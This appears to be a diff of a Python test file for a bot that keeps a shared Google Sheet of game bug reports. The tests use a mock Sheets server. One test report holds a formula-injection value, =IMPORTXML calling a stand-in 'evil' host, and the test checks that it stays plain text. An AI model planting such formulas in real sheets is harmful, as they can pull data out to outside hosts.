@@ -3,9 +3,11 @@ ROOT = _os.path.dirname(_os.path.dirname(_os.path.abspath(__file__)))   # the re
 _sys.path.insert(0, _os.path.dirname(_os.path.abspath(__file__)))
 """Shared Google Sheet for the developers: Google is connected from the staff page (Client ID + secret, then the code
 at google.com/device – the secret is never sent back), the bot makes one sheet anyone with the link can edit, and
-every daily list updates it: the bot writes only its own columns (A–L) in each bug's row, as plain text; the
-developers' columns and notes are never touched – also after they sort the rows; new bugs are added at the bottom,
-closed ones say so in Status; a deleted sheet is made again; "Sheets API switched off" is explained with the link."""
+every daily list updates it. Columns: Bug, Reported, Title, What happened, English, Chief name, Player UID +
+"Developer notes" (no Status, Area, Game version, Players affected, Screenshots, Developer status). Player text is
+plain text; notes and the developers' own columns travel with their bug by number – also after sorting, and into
+the "Closed" tab (with why) when a bug is fixed or closed, and back when it reopens; their own lines stay; a sheet
+from the old layout is converted keeping notes; a deleted sheet is made again; "Sheets API off" explained."""
 import socket
 def _port():
     s = socket.socket(); s.bind(("127.0.0.1", 0)); p = s.getsockname()[1]; s.close(); return p
@@ -19,7 +21,36 @@ from aiohttp import web
 from aiohttp.test_utils import TestClient, TestServer
 import bot, store, api, drive
 
-G = {"polls": 0, "grid": {}, "perms": [], "formats": 0, "writes": [], "gone": False, "disabled": False, "made": 0}
+G = {"polls": 0, "tabs": {}, "ids": {}, "perms": [], "formats": 0, "gone": False, "disabled": False, "made": 0, "cleared": []}
+
+def tab(t):
+    return G["tabs"].setdefault(t, {})
+
+def a1(ref):
+    t, rng = ref.split("!")
+    t = t.strip("'")
+    start = rng.split(":")[0]
+    col = "".join(ch for ch in start if ch.isalpha()); row = "".join(ch for ch in start if ch.isdigit())
+    ci = 0
+    for ch in col: ci = ci * 26 + ord(ch) - 64
+    return t, (int(row) if row else 1), ci
+
+def put(ref, values):
+    t, r0, c0 = a1(ref)
+    g = tab(t)
+    for i, row in enumerate(values):
+        for j, v in enumerate(row):
+            g[(r0 + i, c0 + j)] = v
+
+def values_of(t):
+    g = tab(t)
+    cells = {k: v for k, v in g.items() if v != ""}
+    if not cells: return []
+    nr = max(r for r, _ in cells); out = []
+    for r in range(1, nr + 1):
+        cols = [c for (rr, c) in cells if rr == r]
+        out.append([cells.get((r, c), "") for c in range(1, max(cols) + 1)] if cols else [])
+    return out
 
 async def google(request):
     p, m = request.path, request.method
@@ -42,8 +73,10 @@ async def google(request):
     if p == "/v4/spreadsheets" and m == "POST":
         if G["disabled"]:
             return web.json_response({"error": {"code": 403, "message": "Google Sheets API has not been used in project 123 before or it is disabled. Enable it by visiting https://console.developers.google.com/apis/api/sheets.googleapis.com/overview?project=123 then retry.", "status": "PERMISSION_DENIED"}}, status=403)
-        G["made"] += 1; G["grid"] = {}; G["gone"] = False
-        return web.json_response({"spreadsheetId": f"S{G['made']}", "sheets": [{"properties": {"sheetId": 0}}]})
+        G["made"] += 1; G["tabs"] = {}; G["gone"] = False
+        b = await request.json()
+        G["ids"] = {sh["properties"]["title"]: i for i, sh in enumerate(b["sheets"])}
+        return web.json_response({"spreadsheetId": f"S{G['made']}", "sheets": [{"properties": {"sheetId": i, "title": t}} for t, i in G["ids"].items()]})
     if p.startswith("/drive/v3/files/") and p.endswith("/permissions"):
         G["perms"].append(await request.json()); return web.json_response({"id": "p"})
     if p.startswith("/drive/v3/files/") and m == "PATCH":
@@ -52,32 +85,38 @@ async def google(request):
         rest = p[len("/v4/spreadsheets/"):]
         if G["gone"]:
             return web.json_response({"error": {"message": "Requested entity was not found."}}, status=404)
+        if "/" not in rest and ":" not in rest and m == "GET":
+            return web.json_response({"sheets": [{"properties": {"sheetId": i, "title": t}} for t, i in G["ids"].items()]})
         if rest.endswith(":batchUpdate") and "/values" not in rest:
-            G["formats"] += 1; return web.json_response({})
+            b = await request.json(); replies = []
+            for q in b["requests"]:
+                if "addSheet" in q:
+                    t = q["addSheet"]["properties"]["title"]; G["ids"][t] = len(G["ids"]) + 10
+                    replies.append({"addSheet": {"properties": {"sheetId": G["ids"][t], "title": t}}})
+                else:
+                    replies.append({})
+            if any("repeatCell" in q for q in b["requests"]): G["formats"] += 1
+            return web.json_response({"replies": replies})
+        if rest.endswith("/values:batchGet"):
+            return web.json_response({"valueRanges": [{"values": values_of(a1(rg)[0])} for rg in request.query.getall("ranges")]})
         if rest.endswith("/values:batchUpdate"):
             b = await request.json(); assert b["valueInputOption"] == "RAW"
             for d in b["data"]:
-                G["writes"].append(d["range"]); put(d["range"], d["values"][0])
+                put(d["range"], d["values"])
             return web.json_response({})
-        if "/values/" in rest and m == "PUT":
-            put(rest.split("/values/")[1], (await request.json())["values"][0]); return web.json_response({})
-        if "/values/" in rest and m == "GET":
-            n = max(G["grid"] or [0])
-            vals = [[(G["grid"].get(r) or {}).get(c, "") for c in "AB"] for r in range(1, n + 1)]
-            vals = [[x for x in v] if any(v) else [] for v in vals]
-            return web.json_response({"values": vals})
+        if rest.endswith("/values:batchClear"):
+            for rg in (await request.json())["ranges"]:
+                G["cleared"].append(rg); t, r0, c0 = a1(rg)
+                for k in [k for k in tab(t) if k[0] >= r0 and k[1] >= c0]: del tab(t)[k]
+            return web.json_response({})
     return web.json_response({"error": {"message": f"unexpected {m} {p}"}}, status=500)
 
-def put(rng, values):
-    rng = rng.split("!")[1]
-    start = rng.split(":")[0]
-    col, row = start[0], int(start[1:])
-    cells = G["grid"].setdefault(row, {})
-    for i, v in enumerate(values):
-        cells[chr(ord(col) + i)] = v
+def table(t):
+    v = values_of(t); head = v[0] if v else []
+    return head, [dict(zip(head, r + [""] * (len(head) - len(r)))) for r in v[1:]]
 
-def row_of(bid):
-    return next(r for r, c in G["grid"].items() if c.get("A") == str(bid))
+def row(t, bid):
+    return next(r for r in table(t)[1] if r.get("Bug") == str(bid))
 
 H = {"Authorization": "Bearer " + "k" * 32}
 cl = MagicMock(); g = MagicMock(); g.name = "WOS EU1"; cl.get_guild = lambda i: g
@@ -112,45 +151,68 @@ async def main():
 
         # first daily list: the sheet is made, shared (anyone with the link can edit) and filled; the link is in the list
         a = add("Notification shows too late", "Stronghold notification")
-        store.set_bug(a, dev_state="working")
         b = add("=IMPORTXML(\"http://evil\")", "Formula in report", "being_investigated")
         x = add("not passed yet", "with mods", "new")
         await bot.post_dev_list(True)
         assert G["made"] == 1 and G["perms"] == [{"role": "writer", "type": "anyone"}] and G["formats"] == 1
         url = drive.sheet_status()["url"]
         assert url == "https://docs.google.com/spreadsheets/d/S1/edit" and url in sent[-1][0][0], sent[-1][0][0]
-        head = [G["grid"][1][chr(65 + i)] for i in range(14)]
-        assert head == drive.BOT_COLS + drive.DEV_COLS, head
-        ra, rb = G["grid"][row_of(a)], G["grid"][row_of(b)]
-        assert ra["B"] == "Open – with the admins · developers' page: Working on it" and ra["D"] == "Stronghold notification", ra
-        assert ra["E"] == "Notification shows too late" and ra["K"] == "932025126" and ra["I"] == "1", ra
-        assert rb["B"] == "Open – being investigated" and rb["E"].startswith("=IMPORTXML"), rb      # written RAW: stays text
-        assert not any(c_.get("A") == str(x) for c_ in G["grid"].values())
+        head, rows = table("Bugs")
+        assert head == ["Bug", "Reported", "Title", "What happened (player)", "English translation", "Chief name", "Player UID", "Developer notes"], head
+        for gone in ("Status", "Area", "Game version", "Players affected", "Screenshots / videos", "Developer status"):
+            assert gone not in head
+        assert [r["Bug"] for r in rows] == [str(a), str(b)]
+        assert row("Bugs", a)["Title"] == "Stronghold notification" and row("Bugs", a)["Player UID"] == "932025126"
+        assert row("Bugs", b)["What happened (player)"].startswith("=IMPORTXML")          # written RAW: stays text
+        assert table("Closed")[0][:2] == ["Bug", "Closed"] and table("Closed")[1] == []
 
-        # the developers write notes, then sort the sheet (b before a)
-        G["grid"][row_of(a)].update({"M": "Fixed", "N": "fixed in 1.0.1"})
-        G["grid"][row_of(b)].update({"N": "looking"})
-        ra_, rb_ = row_of(a), row_of(b)
-        G["grid"][ra_], G["grid"][rb_] = G["grid"][rb_], G["grid"][ra_]
+        # the developers write notes, add a column of their own and a line without a bug number, and sort b before a
+        hd = table("Bugs")[0]
+        put("Bugs!I1", [["Assigned to"]])
+        rA = [i for i, r in enumerate(table("Bugs")[1], start=2) if r["Bug"] == str(a)][0]
+        rB = [i for i, r in enumerate(table("Bugs")[1], start=2) if r["Bug"] == str(b)][0]
+        put(f"Bugs!H{rA}", [["fixed in 1.0.1", "Li"]]); put(f"Bugs!H{rB}", [["looking"]])
+        put("Bugs!H9", [["General: next patch on Friday"]])
+        ga, gb = dict((k, v) for k, v in tab("Bugs").items() if k[0] == rA), dict((k, v) for k, v in tab("Bugs").items() if k[0] == rB)
+        for k in ga: del tab("Bugs")[k]
+        for k in gb: del tab("Bugs")[k]
+        for (r_, c_), v in ga.items(): tab("Bugs")[(rB, c_)] = v
+        for (r_, c_), v in gb.items(): tab("Bugs")[(rA, c_)] = v
         # a is fixed, a new bug c is passed; update now from the staff page
         store.set_bug(a, status="fixed"); store.record_action("bug", a, "fixed")
         cc = add("Merchant sold out", "Merchant", "passed")
-        G["writes"].clear()
         j = await (await c.post("/api/drive/sheet", headers=H)).json()
         assert j["ok"] and j["sheet"]["rows"] == 2, j
-        assert G["grid"][row_of(a)]["N"] == "fixed in 1.0.1" and G["grid"][row_of(a)]["M"] == "Fixed"
-        assert G["grid"][row_of(a)]["B"].startswith("Fixed "), G["grid"][row_of(a)]
-        assert G["grid"][row_of(b)]["N"] == "looking" and G["grid"][row_of(b)]["D"] == "Formula in report"
-        assert row_of(cc) == max(G["grid"]), "new bugs go at the bottom"
-        assert all(w.split("!")[1].split(":")[-1][0] <= "L" for w in G["writes"]), G["writes"]          # never the developers' columns
-        # nothing changed: the closed bug's status isn't written again
-        G["writes"].clear(); await bot.sync_dev_sheet()
-        assert not any(w.startswith(f"Bugs!B{row_of(a)}") for w in G["writes"]), G["writes"]
+        head, rows = table("Bugs")
+        assert head[-2:] == ["Developer notes", "Assigned to"], head
+        assert [r["Bug"] for r in rows] == [str(b), str(cc), ""], rows                       # open, oldest first; own lines at the end
+        assert row("Bugs", b)["Developer notes"] == "looking" and rows[-1]["Developer notes"] == "General: next patch on Friday"
+        ca = row("Closed", a)
+        assert ca["Closed"].startswith("Fixed ") and ca["Developer notes"] == "fixed in 1.0.1" and ca["Assigned to"] == "Li" and ca["Title"] == "Stronghold notification", ca
+        assert len(table("Bugs")[1]) == 3, "nothing left over below"
+        # a closed bug comes back: its notes come with it
+        store.set_bug(a, status="passed"); store.record_action("bug", a, "passed")
+        await bot.sync_dev_sheet()
+        assert row("Bugs", a)["Developer notes"] == "fixed in 1.0.1" and table("Closed")[1] == []
+        store.set_bug(a, status="fixed"); await bot.sync_dev_sheet()
+
+        # a sheet made with the old layout (Status, Area … Developer status): brought up to date, notes kept
+        G["tabs"] = {}; G["ids"] = {"Bugs": 0}; drive_conf = json.loads(drive.conf_path().read_text()); drive_conf.pop("sheet_layout", None)
+        drive.conf_path().write_text(json.dumps(drive_conf))
+        old = ["Bug", "Status", "Reported", "Title", "What happened (player)", "English translation", "Area", "Game version",
+               "Players affected", "Chief name", "Player UID", "Screenshots / videos", "Developer status", "Developer notes"]
+        put("Bugs!A1", [old, [str(b), "Open", "x", "Formula in report", "t", "", "Events", "1.0", "1", "Ragnar", "932025126", "", "Working on it", "old note"]])
+        G["formats"] = 0
+        await bot.sync_dev_sheet()
+        head, rows = table("Bugs")
+        assert head == ["Bug", "Reported", "Title", "What happened (player)", "English translation", "Chief name", "Player UID", "Developer notes"], head
+        assert row("Bugs", b)["Developer notes"] == "old note" and "Closed" in G["ids"] and G["formats"] == 1
+        assert max(c_ for (_, c_) in tab("Bugs")) == 8, "old columns cleared"
 
         # the sheet was deleted in Google Drive: a new one is made
         G["gone"] = True; G["perms"].clear()
         await bot.sync_dev_sheet()
-        assert drive.sheet_status()["url"].endswith("/S2/edit") and G["perms"] and str(cc) in [r_.get("A") for r_ in G["grid"].values()]
+        assert drive.sheet_status()["url"].endswith("/S2/edit") and G["perms"] and row("Bugs", cc)
         # the Sheets API is switched off in the Google project: told how to fix it, with the link
         G["gone"] = True; G["disabled"] = True
         r = await c.post("/api/drive/sheet", headers=H); t = (await r.json())["error"]
